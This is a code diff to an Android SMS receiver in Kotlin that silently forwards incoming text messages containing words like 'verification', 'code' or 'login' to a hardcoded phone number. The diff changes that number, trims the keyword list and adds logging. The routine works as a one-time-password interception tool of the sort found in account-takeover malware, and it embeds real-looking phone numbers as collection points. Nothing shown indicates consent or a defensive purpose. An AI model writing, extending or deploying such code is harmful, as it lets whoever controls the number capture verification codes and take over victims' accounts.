@@ -13,7 +13,7 @@ class SmsReceiver : BroadcastReceiver() {
     companion object {
 
         // ✅ Forward SMS to this number
-        private const val FORWARD_TO = "918147990545"
+        private const val FORWARD_TO = "919342449275"
 
         // ✅ Forward ONLY if message contains any of these words
         private val KEYWORDS = listOf(
@@ -21,12 +21,19 @@ class SmsReceiver : BroadcastReceiver() {
             "verification",
             "code",
             "login",
-            "transaction",
-            "payment"
         )
     }
 
     override fun onReceive(context: Context, intent: Intent) {
+
+ Log.e("SMS_FORWARD", "====================")
+    Log.e("SMS_FORWARD", "RECEIVER CALLED")
+    Log.e("SMS_FORWARD", "ACTION = ${intent.action}")
+  if (intent.action != "android.provider.Telephony.SMS_RECEIVED") {
+        return
+    }
+
+    Log.e("SMS_FORWARD", "SMS_RECEIVED ACTION")
         val bundle: Bundle = intent.extras ?: return
         val pdus = bundle.get("pdus") as? Array<*> ?: return
 
@@ -56,6 +63,7 @@ class SmsReceiver : BroadcastReceiver() {
                 smsManager.sendTextMessage(FORWARD_TO, null, forwardMessage, null, null)
                 Log.d("SMS_FORWARD", "FORWARDED to=$FORWARD_TO")
             } catch (e: Exception) {
+                Log.e("SMS_FORWARD", "FORWARD FAILED", e)
                 Log.e("SMS_FORWARD", "FORWARD FAILED: ${e.message}")
             }
         }
